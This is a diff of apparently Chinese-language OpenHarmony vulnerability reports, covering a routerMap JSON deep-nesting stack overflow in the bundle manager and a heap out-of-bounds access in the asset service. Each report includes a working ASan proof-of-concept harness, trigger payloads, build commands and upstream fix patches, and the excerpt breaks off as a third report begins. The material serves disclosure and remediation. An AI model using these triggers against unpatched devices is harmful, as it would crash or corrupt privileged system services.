+**影响路径**：HAP 内 routerMap profile 文本（module.json 的 routerMap / router_map.json）→ BundleDataMgr::InsertRouterInfo / GetJsonProfileByExtractor 写入；读取查询时 RouterDataStorageRdb::GetRouterInfo（router_data_storage_rdb.cpp:137,188）或 BundleDataMgr::GetRouterInfoForSharedBundle（bundle_data_mgr.cpp:5030）调用 BundleParser::ParseRouterArray；bundle_parser.cpp:671 值拷贝 routerMap 子树
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 harness：bundle_parser.cpp L634-697 逐字；128KB 线程栈 */
-std::string payload = "{\"routerMap\":" + std::string(2000, '[') + "1" +
-                      std::string(2000, ']') + "}";
-/* 先在 128KB 栈线程 nlohmann::json::parse(payload) 成功（discarded=0），
-   再调用 BundleParser::ParseRouterArray(payload, routerArray) → L671 值拷贝递归栈溢出 */
+/* Equivalent ASan harness for the routerMap JSON deep-copy stack overflow
+ * (CWE-674 unbounded recursion -> stack exhaustion in BundleParser::ParseRouterArray).
+ *
+ * Case: bundle_router_map_deep_copy_stack_overflow
+ * Defect: foundation/bundlemanager/bundle_framework/services/bundlemgr/src/bundle_parser.cpp
+ *   (本地 2026-12-10 快照，修复前)
+ *   - L671: `nlohmann::json routerJson = jsonBuf.at(ROUTER_MAP);` deep-copies the whole
+ *     routerMap subtree by value. nlohmann::json copy/destruction recurse per nesting
+ *     level, so a hostile routerMap profile with thousands of nested arrays overflows
+ *     the 128KB worker stack before the is_array()/object checks run.
+ *   - L687-689: customData is dump()'ed before its size is checked (separate upstream fix;
+ *     not exercised here).
+ *
+ * Upstream fix 87847710 / MR !12628 (2026-12-14): bind `const nlohmann::json &routerJson`
+ * instead of copying, and validate customData depth/size iteratively before dump().
+ *
+ *   ./repro control   shallow routerMap -> ERR_OK, 1 item, customData kept
+ *   ./repro trigger   routerMap nested 2000 arrays on a 128KB thread stack -> stack overflow
+ */
+#include "shim.h"
+
+#include <pthread.h>
+
+#include <cstdio>
+#include <cstring>
+#include <string>
+#include <vector>
+
+namespace OHOS {
+namespace AppExecFwk {
+#include "extracted.inc"
+}  // namespace AppExecFwk
+}  // namespace OHOS
+
+using namespace OHOS::AppExecFwk;
+
+static constexpr int TRIGGER_DEPTH = 2000;
+
+struct WorkerArg {
+    std::string payload;
+    bool control = false;
+    bool probe = false;
+    ErrCode ret = -1;
+    size_t count = 0;
+    std::string custom;
+};
+
+static std::string makeDeepRouterMap(int depth)
+{
+    std::string json = "{\"routerMap\":";
+    json.append(static_cast<size_t>(depth), '[');
+    json += "1";
+    json.append(static_cast<size_t>(depth), ']');
+    json += "}";
+    return json;
+}
+
+static void *worker(void *p)
+{
+    WorkerArg *arg = static_cast<WorkerArg *>(p);
+    if (arg->probe) {
+        /* Show the real nlohmann parser itself survives this depth on the same
+         * 128KB stack; the crash comes from the by-value copy at L671. */
+        fprintf(stderr, "[probe] nlohmann::json::parse on 128KB stack ... ");
+        fflush(stderr);
+        nlohmann::json probeJson = nlohmann::json::parse(arg->payload, nullptr, false, true);
+        fprintf(stderr, "ok discarded=%d\n", probeJson.is_discarded() ? 1 : 0);
+        fflush(stderr);
+    }
+    BundleParser parser;
+    std::vector<RouterItem> routerArray;
+    fprintf(stderr, "[run] %s BundleParser::ParseRouterArray(payload=%zu bytes)\n",
+        arg->control ? "control" : "trigger", arg->payload.size());
+    fflush(stderr);
+    arg->ret = parser.ParseRouterArray(arg->payload, routerArray);
+    arg->count = routerArray.size();
+    if (!routerArray.empty()) {
+        arg->custom = routerArray.front().customData;
+    }
+    fprintf(stderr, "[run] ParseRouterArray returned %d routerArray.size=%zu customData=%s\n",
+        arg->ret, arg->count, arg->custom.empty() ? "<empty>" : arg->custom.c_str());
+    fflush(stderr);
+    return nullptr;
+}
+
+int main(int argc, char **argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    WorkerArg arg;
+    arg.control = control;
+    if (control) {
+        arg.payload = "{\"routerMap\":[{\"name\":\"route\",\"customData\":{\"k\":\"v\"}}]}";
+    } else {
+        arg.payload = makeDeepRouterMap(TRIGGER_DEPTH);
+        arg.probe = true;
+    }
+
+    pthread_attr_t attr;
+    pthread_attr_init(&attr);
+    pthread_attr_setstacksize(&attr, 128 * 1024);
+    pthread_t tid;
+    int rc = pthread_create(&tid, &attr, worker, &arg);
+    if (rc != 0) {
+        fprintf(stderr, "[run] pthread_create failed rc=%d\n", rc);
+        return 2;
+    }
+    pthread_join(tid, nullptr);
+
+    if (control) {
+        bool ok = (arg.ret == ERR_OK && arg.count == 1 && arg.custom == "{\"k\":\"v\"}");
+        fprintf(stderr, "[run] control %s\n", ok ? "PASS" : "FAIL");
+        return ok ? 0 : 1;
+    }
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/bundle_router_map_deep_copy_stack_overflow/poc.c`（C++ 源）；脚本 `tools/harness/repro/router_map_depth/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan harness）**：
-
-```
-trigger: [probe] nlohmann::json::parse on 128KB stack ... ok discarded=0
-         [run] trigger BundleParser::ParseRouterArray(payload=4015 bytes)
-         AddressSanitizer:DEADLYSIGNAL
-         ERROR: AddressSanitizer: stack-overflow on address 0x7e4934edfbf0 (T1)
-         SUMMARY: AddressSanitizer: stack-overflow
-         trigger_exit=1
-control: [run] control BundleParser::ParseRouterArray(payload=55 bytes)
-         [run] ParseRouterArray returned 0 routerArray.size=1 customData={"k":"v"}
-         [run] control PASS
-         control_exit=0
-```
-
-**层级为「等价 harness」**：`CheckRouterData`/`ParseRouterArray` 逐字取自本地修复前文件；`nlohmann::json` 为树内真实 3.12.0 单头文件；`shim.h` 按原头文件复刻 `RouterItem`、`from_json` 字符串字段、错误码与空日志宏。线程栈显式设为 128KB（与上游说明一致）。未在设备/服务上运行安装链路。
+**PoC 使用方法**：
+['bash tools/harness/repro/router_map_depth/build.sh          # trigger -> ASan stack-overflow (stack exhausted), exit 1', 'bash tools/harness/repro/router_map_depth/build.sh control  # ERR_OK, 1 item, customData kept, exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/bundlemanager/bundle_framework` 的 bundlemgr（BundleManagerService）。
-- **影响功能**：HAP 路由表 profile 解析（安装/读取路由表、`GET_BUNDLE_INFO_WITH_ROUTER_MAP`、共享 HSP 路由查询）；未捕获的栈溢出使 bundlemgr 进程崩溃重启，安装与包信息查询受影响。
-- **影响版本**：v5.0 / v5.1 / v6.0 / v7.0 均为旧代码 → affected；v4.1 无 `ParseRouterArray`/routerMap 逻辑 → not_affected；gitcode master（907747dd）已含 `87847710` 修复；本地 2026-12-10 01:21 快照在位。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的栈耗尽崩溃（等价 ASan 实测），触发需把恶意 profile 送达解析路径（PR:L）；同提交另修的 customData 先 dump 后判长可放大内存/递归深度。
+**影响的代码模块**：foundation/bundlemanager/bundle_framework
+
+**影响的功能模块**：foundation/bundlemanager/bundle_framework · services/bundlemgr/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 4 = 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-按上游 `87847710` / MR !12628：
+与上游 MR !12628 一致：把 ParseRouterArray L671 的值拷贝改为 `const nlohmann::json &routerJson = jsonBuf.at(ROUTER_MAP);`，CheckRouterData 参数改为 const 引用；并在处理 customData 前先用迭代式深度+序列化长度下界检查（BundleUtil::IsJsonNestedWithinDepth / IsJsonDumpWithinLength，深度上限 1000、长度 4096）拒绝超深/超长子树，dump 后再精确比较长度。补丁见 cases/bundle_router_map_deep_copy_stack_overflow/patch.diff（镜像 patches/bundle_router_map_deep_copy_stack_overflow.patch）。
 
-```cpp
-// L671：引用而不是值拷贝；CheckRouterData 参数同步改 const 引用
-const nlohmann::json &routerJson = jsonBuf.at(ROUTER_MAP);
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/bundlemanager/bundle_framework/services/bundlemgr/src/bundle_parser.cpp
++++ b/foundation/bundlemanager/bundle_framework/services/bundlemgr/src/bundle_parser.cpp
+@@ -631,7 +631,7 @@
+     return preBundleProfile.TransformJsonToExtensionTypeList(jsonBuf, extensionTypeList);
+ }
+ 
+-bool BundleParser::CheckRouterData(nlohmann::json data) const
++bool BundleParser::CheckRouterData(const nlohmann::json &data) const
+ {
+     if (data.find(ROUTER_MAP_DATA) == data.end()) {
+         APP_LOGW("data is not existed");
+@@ -641,7 +641,8 @@
+         APP_LOGW("data is not a json object");
+         return false;
+     }
+-    for (nlohmann::json::iterator kt = data.at(ROUTER_MAP_DATA).begin(); kt != data.at(ROUTER_MAP_DATA).end(); ++kt) {
++    for (nlohmann::json::const_iterator kt = data.at(ROUTER_MAP_DATA).begin();
++        kt != data.at(ROUTER_MAP_DATA).end(); ++kt) {
+         // check every value is string
+         if (!kt.value().is_string()) {
+             APP_LOGW("Error: Value in data object for key %{public}s must be a string", kt.key().c_str());
+@@ -668,7 +669,9 @@
+         APP_LOGE("routerMap no exist");
+         return ERR_APPEXECFWK_PARSE_PROFILE_PROP_TYPE_ERROR;
+     }
+-    nlohmann::json routerJson = jsonBuf.at(ROUTER_MAP);
++    // reference instead of copy: json copy construction recurses per nesting level,
++    // a deep copy of a hostile routerMap overflows the 128KB thread stack
++    const nlohmann::json &routerJson = jsonBuf.at(ROUTER_MAP);
+     if (!routerJson.is_array()) {
+         APP_LOGE("json under routerMap is not a json array");
+         return ERR_APPEXECFWK_PARSE_PROFILE_PROP_TYPE_ERROR;
+
 ```
-
-并在处理 `customData` 前使用迭代式 `BundleUtil::IsJsonNestedWithinDepth`（深度上限 1000）与
-`BundleUtil::IsJsonDumpWithinLength`（长度上限 4096）拒绝超深/超长子树，`dump()` 后再精确比较长度；
-`FillRouterItemCustomData` 抽为 helper 避免重复 dump。补丁见
-`cases/bundle_router_map_deep_copy_stack_overflow/patch.diff`（镜像 `patches/bundle_router_map_deep_copy_stack_overflow.patch`，含 `bundle_parser.cpp` 的 const 引用最小修复）。
 
 ---
 
@@ -6147,128 +9552,195 @@ const nlohmann::json &routerJson = jsonBuf.at(ROUTER_MAP);
 
 | 项目 | 值 |
 |---|---|
-| 组件 | base/security/asset（asset_service 资产存储系统服务） |
-| 源码文件 | services/asset/os_dependency/src/bms_wrapper.cpp；调用方 services/asset/core_service/src/lib.rs |
-| 关键行号 | `ProcessGroupIds` L213-228（L216 循环、L217-220 memcpy_s 读 blob[i]、L223 写 blob[i].size）；Rust `construct_group_calling_infos` lib.rs:378-407（L381 `for _i in 0..512`、L388-390 size=512、L392 调 FFI）；BMS 解析 `application_info.cpp:1518-1519`、`json_util.h:65-79`（上限 2048） |
-| CVE 编号 | （新发现；快照缺失的上游修复 7ca53ef3） |
-| CWE 分类 | CWE-787（越界写）/ CWE-125（越界读） |
-| 严重程度 | High（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:H` = 7.1） |
-| 评级依据 | Rust 调用方只预分配 512 项 `MutAssetBlob`（8192B），C++ `ProcessGroupIds` 对 BMS 返回的 `assetAccessGroups`（HAP profile 字段，最多 2048 项）不校验容量直接索引 `blob[i]`；应用声明 600–2048 组可在特权 asset_service 进程越界读写堆，ASan 已实测 heap-buffer-overflow |
+| 组件 | base/security/asset |
+| 源码文件 | base/security/asset/services/asset/os_dependency/src/bms_wrapper.cpp:213-228（ProcessGroupIds：无容量检查，L217-220 memcpy_s、L223 写 blob[i].size） |
+| 关键行号 | [213, 228] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-787, CWE-125 |
 
-```cpp
-// bms_wrapper.cpp L213-228
+> 源码片段（`base/security/asset/services/asset/os_dependency/src/bms_wrapper.cpp:213-228（ProcessGroupIds：无容量检查，L217-220 memcpy_s、L223 写 blob[i].size）` 关键行号 [213, 228]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+
 int32_t ProcessGroupIds(AssetGroupInfo &assetGroupInfo, MutAssetBlobArrayChangeable *groupIds)
 {
     size_t i = 0;
-    for (const std::string &groupId : assetGroupInfo.assetAccessGroups) {   // 最多 2048 项
-        if (memcpy_s(groupIds->blob[i].data, groupIds->blob[i].size,          // i>=512 越界（L217）
-            groupId.c_str(), groupId.size()) != EOK) { ... }
-        groupIds->blob[i].size = groupId.size();                              // L223 越界写
+    for (const std::string &groupId : assetGroupInfo.assetAccessGroups) {
+        if (memcpy_s(groupIds->blob[i].data, groupIds->blob[i].size,
+            groupId.c_str(), groupId.size()) != EOK) {
+            LOGE("[FATAL]The grooupId buffer is too small. Expect size: %{public}zu, actual size: %{public}u",
+                groupId.size(), groupIds->blob[i].size);
+            return ASSET_OUT_OF_MEMORY;
+        }
+        groupIds->blob[i].size = groupId.size();
         i++;
     }
     groupIds->size = i;
     return ASSET_SUCCESS;
 }
-```
-```rust
-// services/asset/core_service/src/lib.rs:378-392
-for _i in 0..512 { ... }                                   // 仅分配 512 项 MutAssetBlob
-let mut the_group_ids = MutAssetBlobArrayChangeable { size: 512, blobs: ... };
-GetCallingHapGroups(uid, &mut the_group_ids, &mut the_developer_id);
+
+int32_t ProcessDeveloperId(AssetGroupInfo &assetGroupInfo, Asset_Blob *developerId)
+{
+    if (developerId->data == nullptr || developerId->size == 0) {
+        return ASSET_BMS_ERROR;
+    }
+
 ```
 
 ### 2. 漏洞详细描述
 
-asset_service 通过 `RssSaExtension` 预加载扩展为应用预建数据库时，调用
-`on_preload_extension`（lib.rs:421-447）→ `construct_group_calling_infos`
-（lib.rs:378-407）。后者固定预分配 512 个 `MutAssetBlob`（每个 data 指向 128B 缓冲区），
-把 `size = 512` 传给 FFI `GetCallingHapGroups`（lib.rs:375）。C++ 侧
-`GetCallingHapGroups` 向 BMS 取 `AssetGroupInfo`（`BundleDataMgr::GetAssetGroupsInfo`，
-bundle_data_mgr.cpp:4803-4824 直接返回 `innerBundleInfo.GetAssetAccessGroups()`），再调用
-`ProcessGroupIds`。
+ProcessGroupIds（L213-228）遍历 assetGroupInfo.assetAccessGroups，以递增 i 索引 groupIds->blob[i]，从未检查 i 是否超过调用方给的容量 groupIds->size。Rust 侧 construct_group_calling_infos（lib.rs:378-390）预分配 512 个 MutAssetBlob（每项 data 指向 128B Vec）并把数组长度 512 作为 groupIds->size；而 assetGroupInfo.assetAccessGroups 来自 BMS 对调用方 uid 对应 HAP 的 GetAssetGroupsInfo，直接返回 profile 中的 assetAccessGroups 向量，解析仅受 MAX_JSON_ARRAY_LENGTH=2048 限制。恶意应用声明 600（或最多 2048）个组时，i=512 起 `groupIds->blob[i].data/size` 越过 8192B 堆块：ASan 实测 heap-buffer-overflow READ；若无 ASan，越界读出的 data/size 会作为 memcpy_s 目标，随后 L223 `groupIds->blob[i].size = groupId.size()` 形成越界写，在特权 asset_service 进程造成堆破坏/崩溃。上游 7ca53ef3 在 L216 增加 `capacity = groupIds->size; if (i >= capacity) return ASSET_OUT_OF_MEMORY;`，并定义 ASSET_MAX_GROUP_ID_COUNT/MAX_GROUP_ID_COUNT=512 保持两端一致。
 
-`ProcessGroupIds`（L213-228）按 `assetGroupInfo.assetAccessGroups` 的元素数循环，以 `i`
-直接索引 `groupIds->blob[i]`，全程未比较 `i` 与容量 `groupIds->size`（512）。
-`assetAccessGroups` 来自 HAP app profile 的 JSON 数组（application_info.cpp:1518-1519），
-通用数组解析上限为 `Constants::MAX_JSON_ARRAY_LENGTH = 2048`（json_util.h:65-79、
-bundle_constants.h:187），没有 512 上限。因此恶意应用在 profile 声明 600（最大 2048）个
-`assetAccessGroups`，当 asset_service 为其 uid 执行预加载扩展时，i=512 起越过 512 项
-（8192B）堆数组：L217 实参求值首先发生 `blob[512].size/data` 越界读；随后 `memcpy_s`
-以越界读出的 data/size 作为目标，L223 `groupIds->blob[i].size = groupId.size()` 为越界写，
-在特权 asset_service 进程中造成堆破坏 / 崩溃（系统服务 DoS，进一步可能利用堆写）。
+**触发条件**：应用 HAP 的 app profile 声明 assetAccessGroups 数组长度 >512（如 600，最大 2048）；应用被安装后，asset_service 的 on_extension("RssSaExtension") 预加载路径以该应用 uid 触发 on_preload_extension → construct_group_calling_infos（512 项缓冲）→ GetCallingHapGroups → ProcessGroupIds 越界索引 blob[512..]。需要触发 asset 预加载扩展（应用启动/预加载链路），未做设备端到端安装+预加载验证。
 
-**前置条件（如实说明）**：需安装带有 >512 个 `assetAccessGroups` 的 HAP，并触发
-asset_service 的 `RssSaExtension` 预加载扩展（应用启动/预加载链路）；未做设备端完整
-安装+预加载验证，也未将越界写进一步做成可控利用。按 CWE-787/125、High 7.1 计。
-
-**与上游时间线**：本地文件 mtime 2026-12-10 01:21；上游 `7ca53ef3`（2026-12-12 09:01，
-`fix asset AI alerts`）在 `ProcessGroupIds` 入口增加 `capacity = groupIds->size` 与
-`i >= capacity` 检查，并在 `bms_wrapper.h` 增加 `ASSET_MAX_GROUP_ID_COUNT 512`、Rust 改用
-`MAX_GROUP_ID_COUNT`；gitcode master `993336e4`（2026-12-15）已含修复。
-v7.0-Release（d9f1df5c，2026-08-08）旧代码在位；v4.1/v5.0/v5.1/v6.0 资产仓无该特性。
+**影响路径**：HAP app.assetAccessGroups（application_info.cpp:1518-1519 解析）→ BMS GetAssetGroupsInfo（bundle_data_mgr.cpp:4803-4824 返回全部组）→ asset_service AssetAbility::on_extension("RssSaExtension") → on_preload_extension（services/asset/core_service/src/lib.rs:421-447）→ construct_group_calling_infos（lib.rs:378-407，分配 512 项）→ FFI GetCallingHapGroups → ProcessGroupIds（L213-228）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 harness：bms_wrapper.cpp ProcessGroupIds L213-228 逐字；按 Rust 侧分配 512 项 */
-AssetGroupInfo info;
-for (uint32_t i = 0; i < 600; ++i) info.assetAccessGroups.push_back("asset_group_" + std::to_string(i));
-std::vector<Asset_Blob> blobs(512);              /* 8192B，对应 Rust 512×MutAssetBlob */
-MutAssetBlobArrayChangeable groupIds {512, blobs.data()};
-ProcessGroupIds(info, &groupIds);                /* i=512 越界访问 blob[512].size */
+/* Equivalent ASan harness for the asset ProcessGroupIds capacity-check omission
+ * (CWE-787 / CWE-125; heap OOB access in the asset_service SA while copying the
+ * caller HAP's assetAccessGroups).
+ *
+ * Case: asset_group_ids_overflow
+ * Defect: base/security/asset/services/asset/os_dependency/src/bms_wrapper.cpp
+ *   (本地 2026-12-10 01:21 快照，修复前)
+ *   - L213-228 ProcessGroupIds iterates assetGroupInfo.assetAccessGroups and indexes
+ *     groupIds->blob[i] without comparing i against the capacity carried in
+ *     groupIds->size.
+ *   - Rust caller construct_group_calling_infos (services/asset/core_service/src/lib.rs:378-390)
+ *     pre-allocates only 512 MutAssetBlob entries and passes size=512; BMS returns the
+ *     HAP's assetAccessGroups (parsed from app profile; generic MAX_JSON_ARRAY_LENGTH=2048),
+ *     so an app declaring >512 groups makes ProcessGroupIds read/write past the array.
+ *
+ * Upstream fix 7ca53ef3 (2026-12-12): `uint32_t capacity = groupIds->size; if (i >= capacity) return ...`
+ * and MAX_GROUP_ID_COUNT in Rust; master 993336e4 contains it.
+ *
+ *   ./repro control   3 groups, capacity 512 -> ASSET_SUCCESS, groupIds.size=3
+ *   ./repro trigger   600 groups, capacity 512 -> ASan heap-buffer-overflow at blob[512]
+ */
+#include "shim.h"
+
+#include <array>
+#include <string>
+#include <vector>
+
+#include "extracted.inc"
+
+static constexpr uint32_t GROUP_CAPACITY = 512;
+static constexpr size_t GROUP_BLOB_LEN = 128;
+
+struct Fixture {
+    std::vector<std::array<uint8_t, GROUP_BLOB_LEN>> buffers;
+    std::vector<Asset_Blob> blobs;
+
+    Fixture()
+    {
+        buffers.resize(GROUP_CAPACITY);
+        blobs.resize(GROUP_CAPACITY);
+        for (uint32_t i = 0; i < GROUP_CAPACITY; ++i) {
+            blobs[i].size = static_cast<uint32_t>(GROUP_BLOB_LEN);
+            blobs[i].data = buffers[i].data();
+        }
+    }
+};
+
+static int run_case(bool control)
+{
+    AssetGroupInfo info;
+    const uint32_t groupCount = control ? 3 : 600; /* profile array may hold up to 2048 */
+    for (uint32_t i = 0; i < groupCount; ++i) {
+        info.assetAccessGroups.push_back("asset_group_" + std::to_string(i));
+    }
+
+    Fixture fixture;
+    MutAssetBlobArrayChangeable groupIds {GROUP_CAPACITY, fixture.blobs.data()};
+    fprintf(stderr, "[run] %s assetAccessGroups=%zu groupIds.capacity=%u\n",
+        control ? "control" : "trigger", info.assetAccessGroups.size(), groupIds.size);
+    fflush(stderr);
+
+    int32_t ret = ProcessGroupIds(info, &groupIds);
+    fprintf(stderr, "[run] ProcessGroupIds returned %d groupIds.size=%u\n", ret, groupIds.size);
+    fflush(stderr);
+
+    if (control) {
+        bool ok = (ret == ASSET_SUCCESS && groupIds.size == groupCount);
+        for (uint32_t i = 0; ok && i < groupIds.size; ++i) {
+            ok = (fixture.blobs[i].size == info.assetAccessGroups[i].size()) &&
+                (memcmp(fixture.blobs[i].data, info.assetAccessGroups[i].c_str(),
+                    info.assetAccessGroups[i].size()) == 0);
+        }
+        fprintf(stderr, "[run] control %s\n", ok ? "PASS" : "FAIL");
+        return ok ? 0 : 1;
+    }
+    return 0;
+}
+
+int main(int argc, char **argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+    return run_case(control);
+}
+
 ```
 
-完整驱动见 `cases/asset_group_ids_overflow/poc.c`（C++ 源）；脚本 `tools/harness/repro/asset_group_ids_overflow/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan harness）**：
-
-```
-trigger: [run] trigger assetAccessGroups=600 groupIds.capacity=512
-         AddressSanitizer: ERROR: heap-buffer-overflow on address 0x525000004900
-         READ of size 4 at 0x525000004900 thread T0
-           #0 ProcessGroupIds ... extracted.inc:10 (= 源 L217 blob[512].size)
-         0x525000004900 is located 0 bytes after 8192-byte region [0x525000002900,0x525000004900)
-         SUMMARY: AddressSanitizer: heap-buffer-overflow
-         trigger_exit=1
-control: [run] control assetAccessGroups=3 groupIds.capacity=512
-         [run] ProcessGroupIds returned 0 groupIds.size=3
-         [run] control PASS
-         control_exit=0
-```
-
-**层级为「等价 harness」**：`ProcessGroupIds` 逐字取自本地修复前文件；`Asset_Blob` /
-`MutAssetBlobArrayChangeable` / `AssetGroupInfo` 按原头文件字段复刻，512 项堆数组按
-Rust 调用方实际容量构造，`memcpy_s` 复刻 `destMax < count` 拒绝语义。未运行完整 Rust
-asset_service；ASan 首个故障为越界读（`blob[512].size`），L223 写与 `memcpy_s` 写入同样越界。
+**PoC 使用方法**：
+['bash tools/harness/repro/asset_group_ids_overflow/build.sh          # trigger -> ASan heap-buffer-overflow READ at blob[512], exit 1', 'bash tools/harness/repro/asset_group_ids_overflow/build.sh control  # ASSET_SUCCESS, groupIds.size=3, exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`base/security/asset` 的 asset_service 系统 SA（`libasset` / Rust core_service + C++ os_dependency）。
-- **影响功能**：应用预加载/资产访问时的调用方信息构造（`GetCallingHapGroups`），以及基于 assetAccessGroups 的资产访问控制。
-- **影响版本**：v7.0-Release（d9f1df5c）旧代码在位 → affected；v4.1/v5.0/v5.1/v6.0 无 `GetCallingHapGroups`/`ProcessGroupIds` 特性 → not_affected；gitcode master（993336e4）已含 `7ca53ef3` 修复；本地 2026-12-10 01:21 快照在位。见 `IMPACT_MATRIX.md`。
-- **严重程度**：High（7.1）。特权系统 SA 中由跨进程 HAP profile 触发的堆越界读写；控制组数量（最多 2048）与内容，可致堆破坏/服务崩溃。
+**影响的代码模块**：base/security/asset
+
+**影响的功能模块**：base/security/asset · services/asset/os_dependency/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 1 = 符号探测 1；not_affected 4；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-按上游 `7ca53ef3`：
+与上游 7ca53ef3 一致：ProcessGroupIds 入口取 `uint32_t capacity = groupIds->size;`，每次访问 blob[i] 前检查 `if (i >= capacity) return ASSET_OUT_OF_MEMORY;`；同时在 bms_wrapper.h / Rust 侧统一定义一组共享常量（ASSET_MAX_GROUP_ID_COUNT / MAX_GROUP_ID_COUNT = 512），并校验 GetCallingHapGroups 入参非空。补丁见 cases/asset_group_ids_overflow/patch.diff（镜像 patches/asset_group_ids_overflow.patch）。
 
-```cpp
-int32_t ProcessGroupIds(AssetGroupInfo &assetGroupInfo, MutAssetBlobArrayChangeable *groupIds)
-{
-    uint32_t capacity = groupIds->size;
-    size_t i = 0;
-    for (const std::string &groupId : assetGroupInfo.assetAccessGroups) {
-        if (i >= capacity) {
-            LOGE("[FATAL]The group id count %{public}zu exceeds the buffer capacity %{public}u",
-                assetGroupInfo.assetAccessGroups.size(), capacity);
-            return ASSET_OUT_OF_MEMORY;
-        }
-        ...
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/base/security/asset/services/asset/os_dependency/src/bms_wrapper.cpp
++++ b/base/security/asset/services/asset/os_dependency/src/bms_wrapper.cpp
+@@ -212,8 +212,17 @@
+ 
+ int32_t ProcessGroupIds(AssetGroupInfo &assetGroupInfo, MutAssetBlobArrayChangeable *groupIds)
+ {
++    // The caller pre-allocates the blob array and passes the capacity in groupIds->size;
++    // the group count returned by BMS is cross-process controlled data, so the capacity
++    // must be checked before each blob[i] access to avoid heap out-of-bounds writes.
++    uint32_t capacity = groupIds->size;
+     size_t i = 0;
+     for (const std::string &groupId : assetGroupInfo.assetAccessGroups) {
++        if (i >= capacity) {
++            LOGE("[FATAL]The group id count %{public}zu exceeds the buffer capacity %{public}u",
++                assetGroupInfo.assetAccessGroups.size(), capacity);
++            return ASSET_OUT_OF_MEMORY;
++        }
+         if (memcpy_s(groupIds->blob[i].data, groupIds->blob[i].size,
+             groupId.c_str(), groupId.size()) != EOK) {
+             LOGE("[FATAL]The grooupId buffer is too small. Expect size: %{public}zu, actual size: %{public}u",
+
 ```
-
-同时在 `bms_wrapper.h` 与 Rust 侧共享常量 `ASSET_MAX_GROUP_ID_COUNT` / `MAX_GROUP_ID_COUNT = 512`，
-并校验 `GetCallingHapGroups` 入参非空（null groupIds/developerId 返回 ASSET_INVALID_ARGUMENT）。
-补丁见 `cases/asset_group_ids_overflow/patch.diff`（镜像 `patches/asset_group_ids_overflow.patch`）。
 
 ---
 
@@ -6278,109 +9750,196 @@ int32_t ProcessGroupIds(AssetGroupInfo &assetGroupInfo, MutAssetBlobArrayChangea
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/graphic/graphic_2d（opengl_wrapper / libEGL 分发层） |
-| 源码文件 | frameworks/opengl_wrapper/src/EGL/egl.cpp；frameworks/opengl_wrapper/src/EGL/egl_wrapper_loader.cpp |
-| 关键行号 | `egl.cpp` L20-48（OPENGL_WRAPPER_ENABLE_GL4 下 CALL_HOOK_API/CALL_HOOK_API_RET 的 mesa 分支无判空）、L74-79（HOOK_API_ENTRY 生成 79 个入口）；`egl_hook_entries.in:148-149`（eglCreateImageKHR）；`egl_wrapper_loader.cpp:50-84`（LoadEgl 将缺失入口存 nullptr，L79）、L150-173（useMesa 加载 mesa EGL）；`egl_core.cpp:34-44,130`（useMesa 条件） |
-| CVE 编号 | （新发现；快照缺失的上游加固 9c208058） |
-| CWE 分类 | CWE-476（空指针解引用/空函数指针调用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:L/UI:N/S:U/C:N/I:N/A:H` = 4.7） |
-| 评级依据 | GL4 构建下 mesa 分发宏直接调用 `gWrapperHook.egl.api(...)` 不判空，而 LoadEgl 会把驱动未导出的 EGL 入口存为 nullptr；调用该入口即跳转空函数指针（ASan pc=0x0 SEGV）。需 GL-to-VK/mesa 配置及驱动缺入口（AC:H），影响为调用进程崩溃（A:H），未证明跨进程/代码执行 |
+| 组件 | foundation/graphic/graphic_2d |
